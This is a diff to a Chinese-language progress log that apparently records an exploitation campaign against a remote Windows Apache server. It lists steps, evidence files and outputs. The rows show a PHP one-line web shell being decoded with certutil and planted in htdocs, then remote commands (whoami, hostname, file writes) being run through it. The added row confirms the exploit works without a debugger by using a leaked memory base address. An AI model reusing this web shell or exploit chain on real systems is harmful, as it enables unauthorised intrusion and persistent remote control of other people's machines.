@@ -38,6 +38,7 @@
 | 2026-12-20 17:11 UTC | 远端 r4（marker） | `[OK]` | `MARKER ...\Apache24\rverify b'remote-ok\r\n'`；`B2 RESP 378` | `evidence/remote_r4_run.txt` |
 | 2026-12-20 | 远端 r5/r6（落盘 z.php） | `[OK]` | `certutil -decode c84 ..\..\htdocs\z.php` 成功；`htdocs/z.php` 27 B = `<?php $_GET[0]($_GET[1]);?>` | `evidence/remote_r5_run.txt`、`evidence/remote_r6_run.txt` |
 | 2026-12-20 | 远端驻留 shell 读回 | `[OK]` | `z.php?0=system&1=whoami` → `desktop-0nca0io\eq59`；`hostname` → `DESKTOP-0NCA0IO`；`echo zprobe>zprobe.txt` 成功 | `docs/REMOTE_100_64_0_6_2026-12-21.md` §5、`win/zverify.py` |
+| 2026-12-20 17:35 UTC | 远端 r7（无调试器复验） | `[OK]` | `--tag r7 --no-debugger --use-leak-h`：无调试器进程、`rd.out.txt` 未触碰；`LEAK base=0x72f70000 hits=86`；`A2 H=0x2891408`（与 r4 的 `0x2091408` 不同，证明来自当次泄漏反解）；`B2 RESP 378`；`MARKER ...\r7verify b'r7-ok\r\n'` | `evidence/remote_r7_run.txt` |
 
 ## 失败归因（可复用）
 
